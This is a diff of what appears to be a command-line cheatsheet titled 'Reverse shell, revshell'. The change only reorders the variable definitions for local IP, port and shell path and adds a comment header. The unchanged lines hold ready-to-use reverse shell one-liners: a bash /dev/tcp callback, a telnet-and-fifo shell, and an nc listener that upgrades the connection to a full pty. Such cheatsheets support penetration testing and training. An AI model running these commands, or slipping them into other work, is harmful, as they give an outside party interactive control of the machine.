@@ -1,9 +1,6 @@
 % Reverse shell, revshell
 
-$ local_ip: echo $(ip -br a sh dev tun0 2>/dev/null||ip -br a sh dev eth0) | awk '{print $3}' | cut -d '/' -f1
-$ port: echo '443 1234 4444 32000' | tr ' ' '\n'
-$ shell: echo '/bin/bash /bin/zsh /bin/ash /bin/dash /bin/ksh /bin/sh bash zsh ash dash ksh sh' | tr ' ' '\n'
-
+; ## Useful command lines
 # bash
 bash -c 'exec <shell> -i &>/dev/tcp/<local_ip>/<port> <&1'
 
@@ -33,3 +30,7 @@ TF=$(mktemp -u); mkfifo $TF && telnet <local_ip> <port> 0<$TF | <shell> 1>$TF
 
 # stabilized fancy beefy gordita crunch shell
 stty raw -echo; (echo 'python3 -c "import pty;pty.spawn(\"<shell>\")" || python -c "import pty;pty.spawn(\"<shell>\")"' ;echo "stty$(stty -a | awk -F ';' '{print $2 $3}' | head -n 1)"; echo reset; echo id;cat) | nc -lvnp <port> && reset
+
+$ local_ip: echo $(ip -br a sh dev tun0 2>/dev/null||ip -br a sh dev eth0) | awk '{print $3}' | cut -d '/' -f1
+$ port: echo '443 1234 4444 32000' | tr ' ' '\n'
+$ shell: echo '/bin/bash /bin/zsh /bin/ash /bin/dash /bin/ksh /bin/sh bash zsh ash dash ksh sh' | tr ' ' '\n'
